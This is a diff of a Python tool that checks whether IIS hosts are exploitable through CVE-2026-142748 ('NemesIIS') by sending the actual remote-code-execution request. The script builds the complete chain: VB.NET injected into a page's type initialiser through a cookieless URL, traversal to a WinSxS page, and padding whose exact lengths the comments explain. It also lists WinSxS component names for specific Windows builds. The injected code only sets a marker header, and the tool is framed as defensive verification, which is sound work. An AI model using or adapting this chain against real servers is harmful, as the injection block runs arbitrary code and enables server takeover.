@@ -1,51 +1,58 @@
 #!/usr/bin/env python3
 """
-nemesiis_verify.py -- active exploit verification for CVE-2026-142748 (NemesIIS).
+nemesiis_verify.py -- active verification for CVE-2026-142748 (NemesIIS).
 
-    *** THIS SCRIPT SENDS THE ACTUAL EXPLOIT PAYLOAD. ***
+    *** THIS SCRIPT SENDS THE ACTUAL EXPLOIT REQUEST. ***
     Run only against systems you own and are authorised to test.
 
-Sends the writeup's one-shot RCE as a single GET request and checks whether
-the response contains proof of server-side code execution: a custom HTTP
-header (X-Marker by default) whose value matches the unique token this script
-generated or the operator supplied with --marker.
+Defensive use: confirm that a host is exploitable before remediation, and
+that it no longer is afterwards. The injected code only sets a response
+header (X-Marker) to a token generated for this run.
 
 Usage:
 
   python3 nemesiis_verify.py <target>
   python3 nemesiis_verify.py https://10.0.0.5:8443 --marker my-unique-id
   python3 nemesiis_verify.py 10.0.0.5 --dry-run
-  python3 nemesiis_verify.py 10.0.0.5 --winsxs-component <other_component_dir>
+  python3 nemesiis_verify.py 10.0.0.5 --winsxs-component <name> [--winsxs-component <name> ...]
 
-Verdicts:
+What it sends:
 
-  VULNERABLE       The response contains the marker header with the exact
-                   value. This is definitive proof of remote code execution.
-                   Exit code 1.
+  1. GET /                       baseline (is the server answering?)
+  2. one verification GET per WinSxS component name, until the marker
+     comes back. Without --winsxs-component the built-in list is used.
+  3. GET /                       health check; a changed answer is reported
 
-  NOT_CONFIRMED    The marker header is absent or has a different value.
-                   This does NOT prove the host is patched -- the WinSxS
-                   component path varies between Windows builds, the
-                   target framework may not be in the vulnerable config,
-                   or the padding length may need adjustment. Try
-                   --winsxs-component or --padding if unsure.
-                   Exit code 0.
+Verdicts and exit codes:
 
-  ERROR            Network or TLS failure.  Exit code 2.
+  VULNERABLE     1   The response carries X-Marker with this run's token:
+                     code sent in the URL ran on the server.
+
+  NOT_CONFIRMED  0   The server answered, no marker. NOT proof of a patch.
+                     404: the component name is not on the host, or IIS
+                          Request Filtering denied the URL.
+                     400: patched, legacy path handling off (httpRuntime
+                          targetFramework >= 4.6.2), or the cookieless
+                          ISAPI filter is removed.
+
+  INCONCLUSIVE   3   Every request was redirected or refused before it
+                     reached ASP.NET (3xx, 401/403, 429, 502-504). Test the
+                     URL the application really answers on.
+
+  ERROR          2   No HTTP answer, or bad arguments.
 
 Limitations:
 
-  * The WinSxS component directory name changes across Windows builds.
-    The default is the one from the public writeup.  If the target runs
-    a different build, the page does not exist and exploitation fails
-    silently.  Use Get-NemesIISHostState.ps1 to enumerate WinSxS
-    candidates on the host, then pass the right one here.
-
-  * The app must be in the legacy-path-handling configuration
-    (httpRuntime targetFramework < 4.6.2 or unset) and the default.aspx
-    at the WinSxS path must be VB.NET or have no Language declaration.
-
-  * A single negative result is not proof of safety.
+  * The WinSxS component directory name differs between Windows builds. The
+    built-in list has the public writeup's name and the two Windows Server
+    2022 (build 20348) names. For other builds take the name from
+    Get-NemesIISHostState.ps1 ("WinSxS webadmin comps") and pass it here.
+  * Tests the site root only, not an application in a sub-path.
+  * Not yet run against a patched host; the host check (System.Web.dll
+    version) stays the authoritative answer on patch state.
+  * Each successful run compiles one page on the target: a file under
+    "Temporary ASP.NET Files", loaded until the app pool recycles, and a
+    LIKELY line in the IIS log (user agent nemesiis-verify/1.0).
 
 Reference: https://www.slcyber.io/research/nemesiis-writeup
 """
@@ -53,9 +60,9 @@ Reference: https://www.slcyber.io/research/nemesiis-writeup
 from __future__ import annotations
 
 import argparse
-import hashlib
 import http.client
 import ipaddress
+import re
 import ssl
 import sys
 import uuid
@@ -63,11 +70,28 @@ from urllib.parse import quote, urlsplit
 
 UA = "nemesiis-verify/1.0 (authorised exploit verification)"
 
-# Default WinSxS component from the public writeup.
-DEFAULT_WINSXS = (
+# A marker that goes into the request unescaped. Anything outside this set
+# (a slash, a quote, whitespace, non-ASCII, or an over-long value) corrupts
+# the request path and makes every verdict meaningless, so reject it early.
+MARKER_RE = re.compile(r"\A[A-Za-z0-9._-]{1,64}\Z")
+
+# The page the chain compiles: default.aspx of the "aspnet_webadmin" WinSxS
+# component. The directory name carries the component version and a hash, so
+# it differs between Windows builds. Every name here is tried in turn; a name
+# that does not exist on the target just answers 404.
+DEFAULT_WINSXS = (                      # the public writeup's example
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_"
     "4.0.15920.100_none_e62aa92153a1f37b"
 )
+KNOWN_WINSXS = (
+    DEFAULT_WINSXS,
+    # Windows Server 2022 (20348), confirmed on the lab host 2026-12-09
+    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f",
+)
+WINSXS_RE = re.compile(r"\A[A-Za-z0-9._-]{1,200}\Z")
+
+EXIT_NOT_CONFIRMED, EXIT_VULNERABLE, EXIT_ERROR, EXIT_INCONCLUSIVE = 0, 1, 2, 3
 
 COLOUR_RED = "\033[1;31m"
 COLOUR_GREEN = "\033[0;32m"
@@ -138,80 +162,82 @@ LQ  = "%E2%80%9C"       # U+201C  "
 RQ  = "%E2%80%9D"       # U+201D  "
 
 
-def _enc(text: str) -> str:
-    """Percent-encode a VB.NET fragment for use in a URL path.
+# Number of "/.../" segments (Gadget A). Each one is ".." to the legacy path
+# normaliser; surplus ones are clamped at the drive root, so 8 covers a web
+# root up to seven directories deep (C:\inetpub\wwwroot is two).
+TRAVERSAL_DEPTH = 8
 
-    Leaves A-Z a-z 0-9 and a few safe punctuation unencoded; encodes
-    everything else including spaces, #, =, (, ), etc.
+
+def vb_block(marker: str, header: str = "X-Marker") -> str:
+    """The injected VB.NET, percent-encoded exactly as in the writeup.
+
+    It becomes one path segment, so it must not contain "/" (the marker and
+    header name are validated for that before this is called).
     """
-    return quote(text, safe="ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789-._~")
-
-
-def build_payload_path(marker: str, winsxs: str, padding: int) -> str:
-    """Construct the exploit URL path.
-
-    Structure (from the public writeup's TL;DR):
-      /(X(A))/<vb_block>/<traversal>/<winsxs_target>/default.aspx/<pad>/..?\\..\\..\\..\\..\\..\\..\\..?x
-
-    The VB.NET block injects code into the compiled .aspx page that sets
-    a custom response header to the marker value, then ends the response.
-    """
-    # -- VB.NET injection block --
-    # The leading fragment closes the context the injection lands in.
-    # Then the #If / End Sub / Shared Sub New pattern hijacks the class
-    # constructor so the payload runs on first compilation.
-    vb_lines = [
-        f":{RQ},1)",                                              # close injected context
-        f"{SEP}{_enc('#If P=0 Then')}",
-        f"{SEP}{_enc('End Sub')}",
-        f"{SEP}{_enc('Shared Sub New')}",
-        f"{SEP}{_enc('Dim r=HttpContext.Current.Response')}",
-        f"{SEP}r.Headers({LQ}X-Marker{RQ})={LQ}{_enc(marker)}{RQ}",
-        f"{SEP}r.End",
-        f"{SEP}{_enc('End Sub')}",
-        f"{SEP}{_enc('Sub R(__ctrl)')}",
-        f"{SEP}{_enc('#Const P=1')}",
-        f"{SEP}{_enc('#If P=0 Then')}",
-        f"{SEP}{_enc(chr(39))}",                                  # trailing apostrophe (comment)
+    lines = [
+        f":{RQ},1)",                    # ':' forces the long-path branch; ”,1) closes #ExternalSource("
+        "%23If%20P=0",
+        "End%20Sub",
+        "Shared%20Sub%20New",           # type initialiser: runs before the request fails
+        "Dim%20r=HttpContext.Current.Response",
+        f"r.Headers({LQ}{header}{RQ})={LQ}{marker}{RQ}",
+        "r.End",
+        "End%20Sub",
+        "Sub%20R(__ctrl)",              # swallows the rest of the original Sub
+        "%23Const%20P=1",               # later copies of the file name are skipped
+        "%23EndIf",
+        "'",                            # comments out the rest of the file name
     ]
-    vb_block = "".join(vb_lines)
+    return SEP.join(lines)
 
-    # -- Gadget A: three-dot traversal (eight segments) --
-    traversal = "/.../" * 8
 
-    # -- WinSxS target --
-    target = f"Windows/WinSxS/{winsxs}/default.aspx"
+def build_payload_path(marker: str, winsxs: str, header: str = "X-Marker",
+                       depth: int = TRAVERSAL_DEPTH) -> str:
+    r"""Construct the exploit request target (path and query).
 
-    # -- Padding to push the physical path past 260 characters --
-    pad = "s" * padding
+    Layout, from the public writeup:
 
-    # -- Gadget B: stale-pointer backslash traversal --
-    # /..? starts the query-string trick; \..\ segments follow.
-    backslash = r"/..?\..\..\..\..\..\..\..?x"
+      /(X(A))/<vb>/.../ x depth /Windows/WinSxS/<component>/default.aspx/<pad>/..?<\.. x n>?x
 
-    path = f"/(X(A))/{vb_block}{traversal}{target}/{pad}{backslash}"
-    return path
+    Two lengths have to agree or the request does something else entirely:
+
+    * n, the number of "\.." groups, must equal the number of path segments
+      in front of them (the VB segment, the "..." segments, the four target
+      segments and the "?" that ends up in the path). ASP.NET then reduces
+      Request.Path to "/", which is what lets the ':' and the long URL past
+      its checks. Too few and the answer is a plain 400.
+
+    * <pad> must be exactly 3*n characters. The cookieless rewrite keeps a
+      stale query pointer len(pad)+1 characters after the "?"; that has to
+      land on the second "?", i.e. right behind the 1+3*n characters of
+      "?\..\.. ...". A longer pad points past the end of the buffer: IIS then
+      reads unrelated process memory and the worker process can crash.
+    """
+    segments = ([vb_block(marker, header)] + ["..."] * depth
+                + ["Windows", "WinSxS", winsxs, "default.aspx"])
+    n = len(segments) + 1               # +1: the "?" pseudo-segment
+    pad = "s" * (3 * n)
+    return ("/(X(A))/" + "/".join(segments) + "/" + pad
+            + "/..?" + "\\.." * n + "?x")
 
 
 # ---------------------------------------------------------------------------
 # HTTP request
 # ---------------------------------------------------------------------------
 
-def send_exploit(scheme: str, host: str, port: int, path: str,
-                 timeout: float, verify_tls: bool) -> dict:
-    """Send the exploit GET and return status + headers."""
+def http_get(scheme: str, host: str, port: int, path: str,
+             timeout: float, verify_tls: bool) -> dict:
+    """Send one GET and return status + headers (lower-cased names)."""
     bare = host.strip("[]")
     if scheme == "https":
         ctx = ssl.create_default_context()
         if not verify_tls:
             ctx.check_hostname = False
             ctx.verify_mode = ssl.CERT_NONE
-        kwargs = {"context": ctx, "timeout": timeout}
-        if not is_ip_literal(bare):
-            kwargs["server_hostname"] = bare
-        conn = http.client.HTTPSConnection(host, port, **kwargs)
+        conn = http.client.HTTPSConnection(bare, port, context=ctx,
+                                           timeout=timeout)
     else:
-        conn = http.client.HTTPConnection(host, port, timeout=timeout)
+        conn = http.client.HTTPConnection(bare, port, timeout=timeout)
 
     try:
         conn.putrequest("GET", path, skip_host=True, skip_accept_encoding=True)
@@ -223,18 +249,47 @@ def send_exploit(scheme: str, host: str, port: int, path: str,
         conn.endheaders()
 
         resp = conn.getresponse()
-        body = resp.read(8192)
-        headers = {k.lower(): v for k, v in resp.getheaders()}
+        resp.read(8192)
         return {
             "status": resp.status,
-            "headers": headers,
-            "body_len": len(body),
+            "headers": {k.lower(): v for k, v in resp.getheaders()},
         }
     finally:
         try:
             conn.close()
         except Exception:
             pass
+
+
+# Answers that mean something in front of ASP.NET took the request: a redirect
+# (http -> https, login), an auth or WAF block, rate limiting, a dead backend.
+BLOCKED_STATUSES = frozenset({301, 302, 303, 307, 308, 401, 403, 405, 406,
+                              407, 429, 502, 503, 504})
+
+STATUS_HINTS = {
+    400: "rejected before the page was compiled: the host is patched, the "
+         "application targets .NET 4.6.2 or later (legacy path handling off), "
+         "or the cookieless filter is not active",
+    404: "page not found: this WinSxS component is not on the host, or IIS "
+         "Request Filtering denied the URL (404.5)",
+    500: "the request reached ASP.NET but the injected code did not run",
+}
+
+
+def classify(attempts) -> str:
+    """Overall verdict from the per-component attempts.
+
+    Each attempt is a dict with "status" (int or None), "marker" (the header
+    value or "") and "error" (str or None).
+    """
+    if any(a["marker"] for a in attempts):
+        return "VULNERABLE"
+    answered = [a for a in attempts if a["status"] is not None]
+    if not answered:
+        return "ERROR"
+    if all(a["status"] in BLOCKED_STATUSES for a in answered):
+        return "INCONCLUSIVE"
+    return "NOT_CONFIRMED"
 
 
 # ---------------------------------------------------------------------------
@@ -248,29 +303,47 @@ def main(argv=None) -> int:
             "Sends the actual RCE payload and checks for proof of code execution.\n"
             "Run ONLY against systems you own and are authorised to test."
         ),
+        epilog=(
+            "exit codes: 0 NOT_CONFIRMED, 1 VULNERABLE, 2 ERROR, "
+            "3 INCONCLUSIVE (blocked or redirected before ASP.NET)"
+        ),
         formatter_class=argparse.RawDescriptionHelpFormatter,
     )
     ap.add_argument("target", help="URL or host[:port] to test")
     ap.add_argument("--marker", default=None,
-                    help="custom X-Marker value (default: random UUID4)")
-    ap.add_argument("--winsxs-component", default=DEFAULT_WINSXS,
-                    help="WinSxS component directory name (varies by Windows build)")
-    ap.add_argument("--padding", type=int, default=250,
-                    help="length of the 's' padding run (default 250)")
-    ap.add_argument("--timeout", type=float, default=15.0)
+                    help="marker value, [A-Za-z0-9._-]{1,64} "
+                         "(default: random UUID4)")
+    ap.add_argument("--winsxs-component", action="append", metavar="NAME",
+                    help="WinSxS component directory to try; repeatable. "
+                         "Default: every name in the built-in list. Take the "
+                         "host's own from Get-NemesIISHostState.ps1.")
+    ap.add_argument("--timeout", type=float, default=30.0,
+                    help="seconds per request (default 30; the first hit "
+                         "compiles a page, which takes a few seconds)")
     ap.add_argument("--verify-tls", action="store_true",
                     help="verify TLS certificates (default: skip verification)")
     ap.add_argument("--dry-run", action="store_true",
-                    help="print the full request without sending it")
+                    help="print the requests without sending anything")
     args = ap.parse_args(argv)
 
     marker = args.marker or str(uuid.uuid4())
+    if not MARKER_RE.match(marker):
+        print("bad --marker: use 1-64 characters from A-Z a-z 0-9 . _ -",
+              file=sys.stderr)
+        return EXIT_ERROR
+
+    components = list(dict.fromkeys(args.winsxs_component or KNOWN_WINSXS))
+    for comp in components:
+        if not WINSXS_RE.match(comp):
+            print(f"bad --winsxs-component: {comp!r} (a directory name, "
+                  "no slashes)", file=sys.stderr)
+            return EXIT_ERROR
 
     try:
         scheme, host, port = parse_target(args.target)
     except ValueError as exc:
         print(f"bad target: {exc}", file=sys.stderr)
-        return 2
+        return EXIT_ERROR
 
     # Resolve scheme and port.
     if scheme and port:
@@ -282,68 +355,116 @@ def main(argv=None) -> int:
     else:
         scheme, port = "https", 443
 
-    path = build_payload_path(marker, args.winsxs_component, args.padding)
-
     print("NemesIIS exploit verification -- CVE-2026-142748")
     print(_c(COLOUR_YELLOW,
              "*** THIS SENDS THE ACTUAL EXPLOIT. Use only on systems you own. ***"))
     print(f"Target : {scheme}://{host}:{port}")
     print(f"Marker : {marker}")
-    print(f"WinSxS : {args.winsxs_component}")
-    print(f"Path   : {len(path)} characters")
+    print(f"WinSxS : {len(components)} component name(s) to try")
 
     if args.dry_run:
-        print(f"\n{_c(COLOUR_CYAN, '-- dry run: request that would be sent --')}")
-        print(f"GET {path} HTTP/1.1")
-        print(f"Host: {host_header(scheme, host, port)}")
-        print(f"User-Agent: {UA}")
-        print("Accept: */*")
-        print("Accept-Encoding: identity")
-        print("Connection: close")
-        print(f"\n(not sent; {len(path)} byte path, marker={marker})")
-        return 0
+        for comp in components:
+            path = build_payload_path(marker, comp)
+            print(f"\n{_c(COLOUR_CYAN, '-- dry run: request that would be sent --')}")
+            print(f"GET {path} HTTP/1.1")
+            print(f"Host: {host_header(scheme, host, port)}")
+            print(f"User-Agent: {UA}")
+            print("Accept: */*")
+            print("Accept-Encoding: identity")
+            print("Connection: close")
+        print(f"\n(nothing sent; {len(components)} request(s), marker={marker})")
+        return EXIT_NOT_CONFIRMED
 
-    print("Sending...\n")
+    def get(path):
+        return http_get(scheme, host, port, path, args.timeout, args.verify_tls)
 
+    # Baseline: is anything answering at all, and what does "healthy" look like?
     try:
-        result = send_exploit(scheme, host, port, path, args.timeout,
-                              args.verify_tls)
+        before = get("/")
     except Exception as exc:
-        print(_c(COLOUR_YELLOW, f"ERROR: {type(exc).__name__}: {exc}"))
-        return 2
+        print(_c(COLOUR_YELLOW,
+                 f"\nERROR -- GET / failed: {type(exc).__name__}: {exc}"))
+        return EXIT_ERROR
+    server = before["headers"].get("server", "-")
+    print(f"GET /  : HTTP {before['status']}  (Server: {server})")
+    print()
 
-    print(f"HTTP {result['status']}")
-    # Show relevant response headers.
-    for hdr in ("x-marker", "server", "x-aspnet-version", "x-powered-by",
-                "content-length", "content-type"):
-        val = result["headers"].get(hdr)
-        if val:
-            print(f"  {hdr}: {val}")
+    attempts = []
+    for comp in components:
+        attempt = {"component": comp, "status": None, "marker": "",
+                   "error": None}
+        try:
+            res = get(build_payload_path(marker, comp))
+            attempt["status"] = res["status"]
+            attempt["marker"] = res["headers"].get("x-marker", "")
+            shown = f"HTTP {res['status']}"
+            if attempt["marker"]:
+                shown += f"  X-Marker: {attempt['marker']}"
+        except Exception as exc:
+            attempt["error"] = f"{type(exc).__name__}: {exc}"
+            shown = attempt["error"]
+        attempts.append(attempt)
+        print(f"  {comp}\n    -> {shown}")
+        if attempt["marker"]:
+            break
 
-    got_marker = result["headers"].get("x-marker", "")
+    # The chain itself does not disturb the worker process. Check anyway: a
+    # dead site after the test is something the operator has to know about.
+    try:
+        after = get("/")
+        if after["status"] != before["status"]:
+            print(_c(COLOUR_YELLOW,
+                     f"\nWARNING: GET / answered HTTP {before['status']} before "
+                     f"the test and HTTP {after['status']} after it."))
+    except Exception as exc:
+        print(_c(COLOUR_YELLOW,
+                 f"\nWARNING: GET / worked before the test and fails now "
+                 f"({type(exc).__name__}: {exc}). Check the application pool."))
 
-    if got_marker == marker:
-        print(f"\n{_c(COLOUR_RED, 'VULNERABLE')} -- X-Marker header matches: "
-              f"remote code execution confirmed.")
+    verdict = classify(attempts)
+    hit = next((a for a in attempts if a["marker"]), None)
+
+    if verdict == "VULNERABLE" and hit["marker"] == marker:
+        print(f"\n{_c(COLOUR_RED, 'VULNERABLE')} -- the response carries "
+              f"X-Marker with this run's value: code sent in the URL ran on "
+              f"the server.")
+        print(f"  Marker    : {marker}")
+        print(f"  Component : {hit['component']}")
+        print("Patch (December 2026 .NET Framework update) and restart the host.")
+        return EXIT_VULNERABLE
+    if verdict == "VULNERABLE":
+        print(f"\n{_c(COLOUR_RED, 'VULNERABLE')} -- an X-Marker header came "
+              f"back, with a value this run did not send.")
         print(f"  Marker sent : {marker}")
-        print(f"  Marker recv : {got_marker}")
-        return 1
-    elif got_marker:
-        print(f"\n{_c(COLOUR_YELLOW, 'UNEXPECTED')} -- X-Marker header present "
-              f"but value differs.")
-        print(f"  Marker sent : {marker}")
-        print(f"  Marker recv : {got_marker}")
-        print("This may indicate a stale compiled page from a previous test.")
-        return 1
-    else:
-        print(f"\n{_c(COLOUR_GREEN, 'NOT_CONFIRMED')} -- X-Marker header absent.")
-        print("This does NOT prove the host is patched. Possible reasons:")
-        print("  - The WinSxS component path does not exist on this Windows build")
-        print("  - The app's httpRuntime targetFramework >= 4.6.2")
-        print("  - The host is actually patched")
-        print("  - Network or WAF interference")
-        print("Run Get-NemesIISHostState.ps1 on the host for the authoritative answer.")
-        return 0
+        print(f"  Marker recv : {hit['marker']}")
+        print("Something on the path sets that header; treat the host as "
+              "vulnerable until the host check says otherwise.")
+        return EXIT_VULNERABLE
+    if verdict == "ERROR":
+        print(f"\n{_c(COLOUR_YELLOW, 'ERROR')} -- no exploit request got an "
+              f"HTTP answer (GET / did). A device in front of the server may "
+              f"be dropping them.")
+        return EXIT_ERROR
+    if verdict == "INCONCLUSIVE":
+        seen = sorted({a["status"] for a in attempts if a["status"]})
+        print(f"\n{_c(COLOUR_YELLOW, 'INCONCLUSIVE')} -- every request was "
+              f"redirected or refused (HTTP {', '.join(map(str, seen))}) "
+              f"before it reached ASP.NET.")
+        print("Test the URL the application really answers on (https, the "
+              "right host name), or from behind the WAF.")
+        return EXIT_INCONCLUSIVE
+
+    print(f"\n{_c(COLOUR_GREEN, 'NOT_CONFIRMED')} -- no X-Marker header came back.")
+    print("This does NOT prove the host is patched.")
+    for status in sorted({a["status"] for a in attempts if a["status"]}):
+        hint = STATUS_HINTS.get(status)
+        if hint:
+            print(f"  HTTP {status}: {hint}")
+    print("If every answer is 404, get the host's own component name from "
+          "Get-NemesIISHostState.ps1\n(WinSxS webadmin comps) and pass it "
+          "with --winsxs-component. The patch state itself is\nthe "
+          "System.Web.dll version that script reports.")
+    return EXIT_NOT_CONFIRMED
 
 
 if __name__ == "__main__":
